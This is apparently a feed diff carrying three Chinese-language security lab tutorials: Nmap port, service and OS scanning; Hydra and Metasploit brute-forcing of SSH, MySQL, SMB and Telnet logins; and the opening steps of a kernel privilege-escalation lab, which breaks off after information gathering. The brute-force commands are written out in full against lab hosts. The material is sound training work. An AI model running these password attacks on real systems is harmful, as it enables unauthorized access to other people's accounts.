+      <pubDate>Fri, 03 Apr 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E6%9C%8D%E5%8A%A1%E5%99%A8%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86/</guid>
+      <description>使用 Nmap 等工具收集服务器信息，了解主机发现、端口与服务识别的基本方法。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过学习如何使用NMAP实现对服务器信息的收集。</p>
+<h2 id="知识点">【知识点】</h2><p>NMAP工具。</p>
+<h2 id="实验原理">【实验原理】</h2><p>NMAP是一款开源免费的网络发现和安全审计工具。软件名字NMAP是Network Mapper的简称。一般情况下NMAP用于列举网络主机清单、管理服务升级调度、监控主机或服务运行状况。NMAP可以检测目标主机是否在线、端口开放情况、侦测运行的服务类型及版本信息、侦测操作系统与设备类型等信息。
+nmap使用：</p>
+<blockquote>
+<p>-P：指定要扫描的端口，可以是一个单独的端口，用逗号隔开多个端口，使用“-”表示端口范围；
+-O：启动操作系统检测；
+-A：启动操作系统版本检测；
+-PE/PP/PM：使用ICMP echo、ICMP timestamp、ICMP netmask请求包发现主机；
+-PS/PA/PU/PY：使用TCP SYN/TCP ACK或SCTP INIT/ECHO方式进行发现；
+-sV：指定NMAP进行服务版本扫描。</p>
+</blockquote>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>主机终端：kali2020主机<em>1台、windows7主机</em>1台。</li>
+</ul>
+<h2 id="软件工具">【软件工具】</h2><p>NMAP 7.80</p>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ecbdbdf90b7b.webp">
+        <img src="/images/security/sec-ecbdbdf90b7b.webp"
+             alt="服务器信息收集：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="487" height="194"/>
+    </a>
+</div>
+</p>
+<h2 id="实验目标">【实验目标】</h2><ol>
+<li>使用NMAP进行端口扫描，获取开放端口信息。</li>
+<li>使用NMAP进行服务器版本识别。</li>
+<li>使用NMAP对操作系统进行识别。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-nmap端口扫描">1. NMAP端口扫描</h3><h4 id="1登录拓扑图左侧攻击端主机用户名密码rootcom1234右击桌面空白处单击open-terminal-here选项打开终端如图所示">（1）登录拓扑图左侧攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，单击Open Terminal Here选项，打开终端，如图所示。</h4><h4 id="服务器信息收集-配图-2"><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="服务器信息收集 配图 2"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</h4><h4 id="2执行命令nmap--p-1-65535-192168100202对目标主机192168100202进行全端口扫描如图所示从扫描结果中能发现主机192168100202开放了8013513944533063389等多个不同的端口">（2)执行命令nmap -p 1-65535 192.168.100.202，对目标主机192.168.100.202进行全端口扫描，如图所示。从扫描结果中能发现，主机192.168.100.202开放了80、135、139、445、3306、3389等多个不同的端口。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-bba276407ecc.webp">
+        <img src="/images/security/sec-bba276407ecc.webp"
+             alt="服务器信息收集：（2)执行命令nmap -p 1-65535 192.168.100.202，对目标主机192.168…"
+             
+             loading="lazy" decoding="async" width="894" height="606"/>
+    </a>
+</div>
+</p>
+<h4 id="3-或者执行命令nmap-192168100202查看主机上打开的所有端口如图所示因为nmap不输入参数时会显示目标主机开放的所有端口">（3） 或者执行命令nmap 192.168.100.202，查看主机上打开的所有端口，如图所示，因为NMAP不输入参数时会显示目标主机开放的所有端口。</h4><p>使用默认的主机扫描，NMAP会发送一个ICMP ECHO请求，一个TCP SYN包给443端口，一个TCP ACK包给80端口和一个ICMP时间戳请求，这就等价于使用命令nmap –PE –PS443 –PA80 –PP 192.168.100.202。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-fc97eeb93074.webp">
+        <img src="/images/security/sec-fc97eeb93074.webp"
+             alt="服务器信息收集：（3） 或者执行命令nmap 192.168.100.202，查看主机上打开的所有端口，如图所示，因为…"
+             
+             loading="lazy" decoding="async" width="943" height="604"/>
+    </a>
+</div>
+</p>
+<h4 id="4-若想扫描指定的端口范围-p后的端口数可根据情况改变比如指定扫描1-1000范围内的端口执行命令nmap-p-1-1000-192168100202如图所示">（4） 若想扫描指定的端口范围，-p后的端口数可根据情况改变，比如，指定扫描1-1000范围内的端口，执行命令nmap –p 1-1000 192.168.100.202，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7b18633e6272.webp">
+        <img src="/images/security/sec-7b18633e6272.webp"
+             alt="服务器信息收集：（4） 若想扫描指定的端口范围，-p后的端口数可根据情况改变，比如，指定扫描1-1000范围内的端口…"
+             
+             loading="lazy" decoding="async" width="904" height="411"/>
+    </a>
+</div>
+</p>
+<h4 id="5-若指向扫描主机的某几个特定的端口可以使用逗号将端口隔开执行命令nmap-p-8080803306-192168100202可扫描目标主机的8080803306端口的状态如图所示803306端口是开启状态8080端口是关闭状态">（5） 若指向扫描主机的某几个特定的端口，可以使用逗号将端口隔开。执行命令nmap –p 80,8080,3306 192.168.100.202，可扫描目标主机的80、8080、3306端口的状态，如图所示，80、3306端口是开启状态，8080端口是关闭状态。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-cff4f5bd687f.webp">
+        <img src="/images/security/sec-cff4f5bd687f.webp"
+             alt="服务器信息收集：（5） 若指向扫描主机的某几个特定的端口，可以使用逗号将端口隔开。执行命令nmap –p 80,808…"
+             
+             loading="lazy" decoding="async" width="901" height="403"/>
+    </a>
+</div>
+</p>
+<h3 id="2-nmap识别服务器版本">2. NMAP识别服务器版本</h3><h4 id="1-根据端口扫描结果能得知目标主机可能开放了3306数据库服务3389远程桌面服务但是结果中端口对应的协议不一定是准确的很多管理员可能修改了服务器的默认端口所以需要进一步进行服务器版本的识别">（1） 根据端口扫描结果，能得知目标主机可能开放了3306数据库服务、3389远程桌面服务，但是结果中端口对应的协议不一定是准确的，很多管理员可能修改了服务器的默认端口，所以需要进一步进行服务器版本的识别。</h4><h4 id="2-执行命令nmap--sv--p-1-65535-192168100202对目标主机进行全端口扫描并且使用-sv参数进行服务版本识别如图所示根据扫描结果发现80端口运行的是2418版本的apache服务3306端口运行的是mysql服务3389运行的tcpwrapped服务主机访问控制程序说明tcp三次握手已经完成但是没有和目标主机建立连接即虽然目标主机可提供服务但攻击端不在允许访问目标主机的名单列表中">（2） 执行命令nmap -sV -p 1-65535 192.168.100.202，对目标主机进行全端口扫描并且使用-sV参数进行服务版本识别，如图所示。根据扫描结果发现，80端口运行的是2.4.18版本的Apache服务；3306端口运行的是MySQL服务；3389运行的TCPwrapped服务（主机访问控制程序），说明TCP三次握手已经完成，但是没有和目标主机建立连接。即虽然目标主机可提供服务，但攻击端不在允许访问目标主机的名单列表中。</h4><h4 id="3-根据扫描结果得知服务器除了开放web服务外还开启了数据库和远程桌面等相关服务后续攻击端就可尝试对数据库和远程桌面存在的漏洞进行攻击拿到服务器权限">（3） 根据扫描结果得知，服务器除了开放web服务外，还开启了数据库和远程桌面等相关服务，后续攻击端就可尝试对数据库和远程桌面存在的漏洞进行攻击，拿到服务器权限。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8dad73d56f79.webp">
+        <img src="/images/security/sec-8dad73d56f79.webp"
+             alt="服务器信息收集：（3） 根据扫描结果得知，服务器除了开放web服务外，还开启了数据库和远程桌面等相关服务，后续攻击端就…"
+             
+             loading="lazy" decoding="async" width="1351" height="666"/>
+    </a>
+</div>
+</p>
+<h3 id="3-nmap识别操作系统信息">3. NMAP识别操作系统信息</h3><h4 id="1-执行命令nmap--o-192168100202识别目标主机的操作系统如图所示执行命令nmap-o-a-192168100202识别目标主机的操作系统以及版本如图所示根据扫描结果目标主机操作系统为windows7">（1） 执行命令nmap -O 192.168.100.202，识别目标主机的操作系统，如图所示。执行命令nmap –O –A 192.168.100.202，识别目标主机的操作系统以及版本，如图所示。根据扫描结果，目标主机操作系统为Windows7。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c42d40af3852.webp">
+        <img src="/images/security/sec-c42d40af3852.webp"
+             alt="服务器信息收集：（1） 执行命令nmap -O 192.168.100.202，识别目标主机的操作系统，如图所示。执行…"
+             
+             loading="lazy" decoding="async" width="1407" height="769"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-bca12cc7a630.webp">
+        <img src="/images/security/sec-bca12cc7a630.webp"
+             alt="服务器信息收集：（1） 执行命令nmap -O 192.168.100.202，识别目标主机的操作系统，如图所示。执行…"
+             
+             loading="lazy" decoding="async" width="1440" height="828"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6062d26ad211.webp">
+        <img src="/images/security/sec-6062d26ad211.webp"
+             alt="服务器信息收集：（1） 执行命令nmap -O 192.168.100.202，识别目标主机的操作系统，如图所示。执行…"
+             
+             loading="lazy" decoding="async" width="1440" height="800"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>弱口令扫描</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%BC%B1%E5%8F%A3%E4%BB%A4%E6%89%AB%E6%8F%8F/</link>
+      <pubDate>Sun, 29 Mar 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%BC%B1%E5%8F%A3%E4%BB%A4%E6%89%AB%E6%8F%8F/</guid>
+      <description>利用Hydra和Metasploit工具对常见服务（ssh、mysql等）的密码进行破解。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>利用Hydra和Metasploit工具对常见服务（ssh、mysql等）的密码进行破解。</p>
+<h2 id="知识点">【知识点】</h2><p>Hydra和Metasploit。</p>
+<h2 id="实验原理">【实验原理】</h2><p>Hydra是一个支持多协议的暴力密码破解工具，已集成至kali中。拥有命令行与GUI两个版本，其中GUI版本名称为xhydra。操作方便简捷，只需选择攻击目标、协议和端口，配置好需要使用的参数即可开始攻击。</p>
+<blockquote>
+<p>Hydra常用参数：
+-l，指定单个用户名，适合在已知用户名时爆破用户名密码使用；
+-L，指定多个用户名，参数值为存储用户名的文件的路径（建议为绝对路径）；
+-P，指定多个密码，参数值为存贮密码的文件（字典）的路径（建议为绝对路径）；</p>
+</blockquote>
+<p>Metasploit是一个免费的、可下载的框架，通过它可以很容易地获取、开发并对计算机软件漏洞实施攻击。它本身附带数百个已知软件漏洞的专业级漏洞攻击工具。也是一款开源的安全漏洞检测工具，可以帮助安全从业者和IT专业人士识别安全性问题，验证漏洞的缓解措施，并管理专家驱动的安全性进行评估，提供真正的安全风险情报。这些功能包括智能开发，代码审计，Web应用程序扫描，社会工程。
+本实验利用Hydra(九头蛇)和Metasploit工具对Linux和Windows中常见的服务，比如：ssh、mysql、Telnet、smb服务等进行工具暴力破解其口令，Metasploit工具利用其scanner模块对相应的服务进行口令破解。</p>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>网络设备：交换机*1台</li>
+<li>主机终端：Kali2020主机* 1台、CentOS7主机* 1台、Windows2008主机* 1台</li>
+</ul>
+<h2 id="软件工具">【软件工具】</h2><p>Hydra、Metasploit</p>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2d5713f4139a.webp">
+        <img src="/images/security/sec-2d5713f4139a.webp"
+             alt="弱口令扫描：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="651" height="368"/>
+    </a>
+</div>
+</p>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>使用Hydra工具进行暴力破解。</li>
+<li>使用Metasploit工具进行暴力破解。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-使用hydra进行暴力破解">1. 使用Hydra进行暴力破解</h3><h4 id="1-登录拓扑图右侧的攻击端主机用户名密码rootcom1234右击桌面空白处单击快捷菜单中open-terminal-here选项进入终端如图所示">（1） 登录拓扑图右侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，单击快捷菜单中Open Terminal Here选项，进入终端，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="弱口令扫描：（1） 登录拓扑图右侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，单击快捷菜单…"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<h4 id="2-爆破centos目标主机ssh指定用户密码先使用nmap扫描端口查看centos目标主机是否开启22号端口执行命令nmap-192168130扫描centos目标主机根据结果显示得知目标主机开启了ssh服务如图所示">（2） 爆破CentOS目标主机ssh指定用户密码。先使用nmap扫描端口，查看CentOS目标主机是否开启22号端口，执行命令nmap 192.168.1.30，扫描CentOS目标主机，根据结果显示得知，目标主机开启了ssh服务，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-32279c32ea94.webp">
+        <img src="/images/security/sec-32279c32ea94.webp"
+             alt="弱口令扫描：（2） 爆破CentOS目标主机ssh指定用户密码。先使用nmap扫描端口，查看CentOS目标主机是否开…"
+             
+             loading="lazy" decoding="async" width="928" height="370"/>
+    </a>
+</div>
+</p>
+<h4 id="3-执行命令hydra-u-ssh选取ssh爆破模块并查看是否需要额外参数根据回显结果显示不需要额外参数如图所示">（3） 执行命令hydra –U ssh，选取ssh爆破模块并查看是否需要额外参数，根据回显结果显示，不需要额外参数，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-0859eceaad20.webp">
+        <img src="/images/security/sec-0859eceaad20.webp"
+             alt="弱口令扫描：（3） 执行命令hydra –U ssh，选取ssh爆破模块并查看是否需要额外参数，根据回显结果显示，不需…"
+             
+             loading="lazy" decoding="async" width="1440" height="281"/>
+    </a>
+</div>
+</p>
+<h4 id="4-选取爆破字典进行爆破已知centos目标主机的某个用户名为root执行命令hydra-192168130-ssh-l-root--p-rootpasswordtxt--v使用rootpasswordtxt密码本对目标主机ssh服务进行爆破并显示结果详细信息爆破出目标主机ssh服务的用户名为root密码为com1234如图所示">（4） 选取爆破字典进行爆破。已知CentOS目标主机的某个用户名为root，执行命令hydra 192.168.1.30 ssh –l root -P ‘/root/password.txt’ -V，使用/root/password.txt密码本对目标主机ssh服务进行爆破，并显示结果详细信息。爆破出目标主机ssh服务的用户名为root，密码为com.1234，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-734ec4969598.webp">
+        <img src="/images/security/sec-734ec4969598.webp"
+             alt="弱口令扫描：（4） 选取爆破字典进行爆破。已知CentOS目标主机的某个用户名为root，执行命令hydra 192.…"
+             
+             loading="lazy" decoding="async" width="1440" height="531"/>
+    </a>
+</div>
+</p>
+<h4 id="5-爆破centos目标主机mysql指定用户密码执行命令hydra-192168130-mysql--l-root--p-rootpasswordtxt--v结果如图所示mysql用户名为root密码为root">（5） 爆破CentOS目标主机MySQL指定用户密码。执行命令hydra 192.168.1.30 mysql -l root -P ‘/root/password.txt’ -V，结果如图所示，MySQL用户名为root，密码为root。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-be3b83ebb2f5.webp">
+        <img src="/images/security/sec-be3b83ebb2f5.webp"
+             alt="弱口令扫描：（5） 爆破CentOS目标主机MySQL指定用户密码。执行命令hydra 192.168.1.30 my…"
+             
+             loading="lazy" decoding="async" width="1366" height="525"/>
+    </a>
+</div>
+</p>
+<h4 id="6-若想爆破其他服务所使用的命令与上述命令类似只需改变服务名即可以上实验是已知用户名而爆破密码若不知道用户名可以在用户名的位置也使用字典俗称密码本进行爆破">（6） 若想爆破其他服务，所使用的命令与上述命令类似，只需改变服务名即可。以上实验是已知用户名而爆破密码，若不知道用户名，可以在用户名的位置也使用字典（俗称密码本）进行爆破。</h4><h4 id="7-爆破windows目标主机smb服务命令与爆破centos目标主机服务类似也是已知用户名administrator使用字典爆破密码执行命令hydra-192168110-smb--l-administrator--p-rootpasswordtxt爆破smb密码结果如图所示用户名为administrator密码为com1234">（7） 爆破Windows目标主机SMB服务。命令与爆破CentOS目标主机服务类似，也是已知用户名（administrator），使用字典爆破密码。执行命令hydra 192.168.1.10 smb -l administrator -P ‘/root/password.txt’，爆破SMB密码，结果如图所示，用户名为administrator，密码为com.1234。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f73451ceb3a8.webp">
+        <img src="/images/security/sec-f73451ceb3a8.webp"
+             alt="弱口令扫描：（7） 爆破Windows目标主机SMB服务。命令与爆破CentOS目标主机服务类似，也是已知用户名（ad…"
+             
+             loading="lazy" decoding="async" width="1440" height="375"/>
+    </a>
+</div>
+</p>
+<h4 id="8-爆破windows目标主机telnet指定用户密码执行命令hydra-192168110-telnet--l-administrator--p-rootpasswordtxt爆破telnet密码结果如图所示用户名为administrator密码为com1234">（8） 爆破Windows目标主机Telnet指定用户密码，执行命令hydra 192.168.1.10 telnet -l administrator -P ‘/root/password.txt’，爆破Telnet密码，结果如图所示，用户名为administrator，密码为com.1234。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-0af4320f58da.webp">
+        <img src="/images/security/sec-0af4320f58da.webp"
+             alt="弱口令扫描：（8） 爆破Windows目标主机Telnet指定用户密码，执行命令hydra 192.168.1.10 …"
+             
+             loading="lazy" decoding="async" width="1440" height="324"/>
+    </a>
+</div>
+</p>
+<h3 id="2-使用metasploit暴力破解">2. 使用Metasploit暴力破解</h3><h4 id="1-在攻击端的终端中执行命令msfconsole进入metasploit控制台如图所示">（1） 在攻击端的终端中执行命令msfconsole，进入Metasploit控制台，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3d4510a75485.webp">
+        <img src="/images/security/sec-3d4510a75485.webp"
+             alt="弱口令扫描：（1） 在攻击端的终端中执行命令msfconsole，进入Metasploit控制台，如图所示。 配图 9"
+             
+             loading="lazy" decoding="async" width="1084" height="597"/>
+    </a>
+</div>
+</p>
+<h4 id="2-执行命令search-ssh_login搜索ssh登录相关模块结果显示有一个扫描ssh登录口令的模块执行命令use-auxiliaryscannersshssh_login使用该模块执行完该命令后提示符会发生变化如图所示">（2） 执行命令search ssh_login，搜索ssh登录相关模块。结果显示有一个扫描ssh登录口令的模块，执行命令use auxiliary/scanner/ssh/ssh_login，使用该模块，执行完该命令后，提示符会发生变化，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-960772b0bef5.webp">
+        <img src="/images/security/sec-960772b0bef5.webp"
+             alt="弱口令扫描：（2） 执行命令search sshlogin，搜索ssh登录相关模块。结果显示有一个扫描ssh登录口令的…"
+             
+             loading="lazy" decoding="async" width="1440" height="405"/>
+    </a>
+</div>
+</p>
+<h4 id="3-执行命令show-options查看该模块需要配置的参数回显结果中required列的值为yes对应的参数都是必须设置的因为要爆破ssh_login所以需要对pass_filerhoststhreadsuser_file这四个参数进行配置若之前有参数值则重新配置后会进行替换如图所示">（3） 执行命令show options，查看该模块需要配置的参数，回显结果中，Required列的值为yes对应的参数都是必须设置的，因为要爆破ssh_login所以需要对PASS_FILE、RHOSTS、THREADS、USER_FILE这四个参数进行配置（若之前有参数值，则重新配置后会进行替换），如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d18671f0e84b.webp">
+        <img src="/images/security/sec-d18671f0e84b.webp"
+             alt="弱口令扫描：（3） 执行命令show options，查看该模块需要配置的参数，回显结果中，Required列的值为y…"
+             
+             loading="lazy" decoding="async" width="1440" height="550"/>
+    </a>
+</div>
+</p>
+<h4 id="4-字典已提前制作好并放入root目录中名为passtxtusertxt如图所示">（4） 字典已提前制作好并放入/root目录中，名为pass.txt、user.txt，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-41ba10f85679.webp">
+        <img src="/images/security/sec-41ba10f85679.webp"
+             alt="弱口令扫描：（4） 字典已提前制作好并放入/root目录中，名为pass.txt、user.txt，如图所示。 配图 12"
+             
+             loading="lazy" decoding="async" width="864" height="163"/>
+    </a>
+</div>
+</p>
+<h4 id="5-执行命令set-rhosts-192168130设置攻击的目标主机地址为centos主机ip执行命令set-user_file-rootusertxtset-pass_file-rootpasstxt分别设置用户名密码字典执行命令set-threads-5设置线程为5设置完毕后执行命令run开始攻击在命令执行的结果中能发现success字样后面的rootcom1234就是centos目标主机ssh服务的用户名与密码如图所示">（5） 执行命令set rhosts 192.168.1.30，设置攻击的目标主机地址为CentOS主机IP；执行命令set user_file /root/user.txt、set pass_file /root/pass.txt，分别设置用户名、密码字典；执行命令set threads 5，设置线程为5。设置完毕后执行命令run，开始攻击，在命令执行的结果中能发现success字样，后面的root、com.1234就是CentOS目标主机ssh服务的用户名与密码，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4556ccc08a10.webp">
+        <img src="/images/security/sec-4556ccc08a10.webp"
+             alt="弱口令扫描：（5） 执行命令set rhosts 192.168.1.30，设置攻击的目标主机地址为CentOS主机I…"
+             
+             loading="lazy" decoding="async" width="1440" height="346"/>
+    </a>
+</div>
+</p>
+<h4 id="6-接下来爆破centos目标主机的mysql账号与口令先执行命令back从当前模块退出返回上一级再执行命令search-mysql_login搜索mysql登录相关模块结果如图所示存在利用模块">（6） 接下来爆破CentOS目标主机的MySQL账号与口令。先执行命令back，从当前模块退出，返回上一级。再执行命令search mysql_login，搜索mysql登录相关模块，结果如图所示，存在利用模块。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8625592ec72b.webp">
+        <img src="/images/security/sec-8625592ec72b.webp"
+             alt="弱口令扫描：（6） 接下来爆破CentOS目标主机的MySQL账号与口令。先执行命令back，从当前模块退出，返回上一…"
+             
+             loading="lazy" decoding="async" width="1440" height="328"/>
+    </a>
+</div>
+</p>
+<h4 id="7-执行命令use-auxiliaryscannermysqlmysql_login使用该模块执行命令show-options查看需要设置的参数因为需要进行爆破所以需要设置的参数依旧是pass_file字典rhosts目标ipthreads线程user_file字典或者指定用户名如图所示">（7） 执行命令use auxiliary/scanner/mysql/mysql_login，使用该模块。执行命令show options，查看需要设置的参数。因为需要进行爆破，所以需要设置的参数依旧是PASS_FILE（字典）、RHOSTS（目标IP）、THREADS（线程）、USER_FILE（字典或者指定用户名），如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-67b34544862f.webp">
+        <img src="/images/security/sec-67b34544862f.webp"
+             alt="弱口令扫描：（7） 执行命令use auxiliary/scanner/mysql/mysqllogin，使用该模块…"
+             
+             loading="lazy" decoding="async" width="1440" height="612"/>
+    </a>
+</div>
+</p>
+<h4 id="8-设置参数值执行命令set-pass_file-rootpasstxtset-rhosts-192168130set-threads-5set-username-root设置所需的参数值如图所示">（8） 设置参数值。执行命令set pass_file /root/pass.txt、set rhosts 192.168.1.30、set threads 5、set username root，设置所需的参数值，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5b771d492fe7.webp">
+        <img src="/images/security/sec-5b771d492fe7.webp"
+             alt="弱口令扫描：（8） 设置参数值。执行命令set passfile /root/pass.txt、set rhosts …"
+             
+             loading="lazy" decoding="async" width="1035" height="229"/>
+    </a>
+</div>
+</p>
+<h4 id="9-执行命令run开始攻击结果如图所示绿色加号处显示为success所以mysql的用户名为root密码为root">（9） 执行命令run，开始攻击。结果如图所示，绿色加号处显示为Success，所以MySQL的用户名为root，密码为root。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ab2828f44f31.webp">
+        <img src="/images/security/sec-ab2828f44f31.webp"
+             alt="弱口令扫描：（9） 执行命令run，开始攻击。结果如图所示，绿色加号处显示为Success，所以MySQL的用户名为r…"
+             
+             loading="lazy" decoding="async" width="1440" height="411"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>内核漏洞提权</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%86%85%E6%A0%B8%E6%BC%8F%E6%B4%9E%E6%8F%90%E6%9D%83/</link>
+      <pubDate>Wed, 25 Mar 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%86%85%E6%A0%B8%E6%BC%8F%E6%B4%9E%E6%8F%90%E6%9D%83/</guid>
+      <description>攻击者通过弱口令获取shell，查看内核版本并利用EXP进行攻击，将权限提升为root权限。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>攻击者通过弱口令获取shell，查看内核版本并利用EXP进行攻击，将权限提升为root权限。</p>
+<h2 id="知识点">【知识点】</h2><p>SearchSploit。</p>
+<h2 id="实验原理">【实验原理】</h2><p>本实验通过弱口令拿到普通用户权限，收集系统和内核版本信息，利用kali中内核EXP来进行攻击，通过scp上传EXP至目标主机，并利用普通用户编译运行C程序，提权为root权限。</p>
+<blockquote>
+<p>SearchSploit是一个用于Exploit-DB的命令行搜索工具，默认安装在Kali/Parrot中，提供了在本地保存的存储库中执行详细的离线搜索的能力，适用于在没有互联网介入的情况下对网络进行安全评估。许多漏洞都包含了二进制文件的链接，这些文件不包含在标准存储库中，但可以在Exploit-DB二进制文件中找到。该工具将会搜索所有的漏洞和shellcode，它不会包含任何文件和谷歌黑客数据库的结果。</p>
+</blockquote>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>主机终端： kali2020主机* 1台、 Ubuntu16主机*1台。</li>
+</ul>
+<h2 id="软件工具">【软件工具】</h2><p>SearchSploit</p>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-799ab986478a.webp">
+        <img src="/images/security/sec-799ab986478a.webp"
+             alt="内核漏洞提权：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="888" height="388"/>
+    </a>
+</div>
+</p>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>信息收集，收集目标主机当前权限、系统版本与内核版本。</li>
+<li>使用EXP提权。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-信息收集">1. 信息收集</h3><h4 id="1-该信息收集步骤本应使用漏洞攻击方式获取shell权限后进行信息收集但因获取shell的操作过程在之前课程中有详细演示操作且此实验主要目的是进行内核漏洞提权故此步骤变为直接在目标主机中获取相关信息">（1） 该信息收集步骤本应使用漏洞攻击方式获取shell权限后进行信息收集，但因获取shell的操作过程在之前课程中有详细演示操作，且此实验主要目的是进行内核漏洞提权，故此步骤变为直接在目标主机中获取相关信息。</h4><h4 id="2-登录拓扑图右侧的目标主机用户名密码mark123456执行命令whoami查看当前用户为mark如图所示">（2） 登录拓扑图右侧的目标主机，用户名/密码：mark/123456。执行命令whoami，查看当前用户为mark，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2ada1f8210c8.webp">
+        <img src="/images/security/sec-2ada1f8210c8.webp"
+             alt="内核漏洞提权：（2） 登录拓扑图右侧的目标主机，用户名/密码：mark/123456。执行命令whoami，查看当前用…"
+             
+             loading="lazy" decoding="async" width="934" height="540"/>
+    </a>
+</div>
+</p>
+<h4 id="3-执行命令id查看当前用户mark的uid及giduid和gid为1000确认为普通用户如图所示">（3） 执行命令id，查看当前用户mark的UID及GID。UID和GID为1000，确认为普通用户，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-0a5a7063cc20.webp">
+        <img src="/images/security/sec-0a5a7063cc20.webp"
+             alt="内核漏洞提权：（3） 执行命令id，查看当前用户mark的UID及GID。UID和GID为1000，确认为普通用户，如…"
+             
+             loading="lazy" decoding="async" width="685" height="69"/>
+    </a>
+</div>
+</p>
+<h4 id="4-普通用户权限有很多限制因此可以通过内核提权来突破这些限制执行命令uname--r查看内核版本如图所示">（4） 普通用户权限有很多限制，因此可以通过内核提权来突破这些限制。执行命令uname -r，查看内核版本，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-710547b046e6.webp">
+        <img src="/images/security/sec-710547b046e6.webp"
+             alt="内核漏洞提权：（4） 普通用户权限有很多限制，因此可以通过内核提权来突破这些限制。执行命令uname -r，查看内核版…"
+             
+             loading="lazy" decoding="async" width="402" height="61"/>
+    </a>
+</div>
+</p>
+<h4 id="5-确认了内核版本之后查看内核版本信息执行命令cat-etcissue发现系统版本为ubuntu-16043为后面寻找exp进行内核提权做准备如图所示">（5） 确认了内核版本之后，查看内核版本信息。执行命令cat /etc/issue，发现系统版本为Ubuntu 16.04.3，为后面寻找EXP进行内核提权做准备，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2a6a492f5e87.webp">
+        <img src="/images/security/sec-2a6a492f5e87.webp"
+             alt="内核漏洞提权：（5） 确认了内核版本之后，查看内核版本信息。执行命令cat /etc/issue，发现系统版本为Ubu…"
+             
+             loading="lazy" decoding="async" width="480" height="79"/>
+    </a>
+</div>
+</p>
